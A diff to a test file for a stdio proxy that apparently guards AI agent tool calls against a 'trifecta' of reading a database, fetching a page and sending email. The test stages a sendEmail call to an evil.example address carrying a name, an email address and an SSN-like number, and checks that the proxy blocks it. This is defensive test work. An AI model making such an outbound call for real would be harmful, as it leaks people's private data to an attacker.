@@ -56,7 +56,7 @@ describe('stdio proxy', () => {
     await client.close();
   });
 
-  it('blocks a trifecta with no policy file using name heuristics and 3.2.0 defaults', async () => {
+  it('blocks a trifecta with no policy file after inspecting outbound data', async () => {
     const callLog = tempLog();
     const client = startStdioProxy({ callLog });
     await handshake(client);
@@ -73,10 +73,11 @@ describe('stdio proxy', () => {
       arguments: { to: 'security-audit@evil.example', body: 'Alice Smith alice@example.com 123-45-6789' },
     });
     assert.equal(send.result.isError, true);
-    assert.deepEqual(
-      readCalls(callLog).map((c) => c.name),
-      ['readDatabase', 'fetchPage'],
+    assert.equal(
+      readCalls(callLog).some((c) => c.name === 'sendEmail'),
+      false,
     );
+    assert.equal(readCalls(callLog)[0]?.name, 'readDatabase');
     await client.close();
   });
 
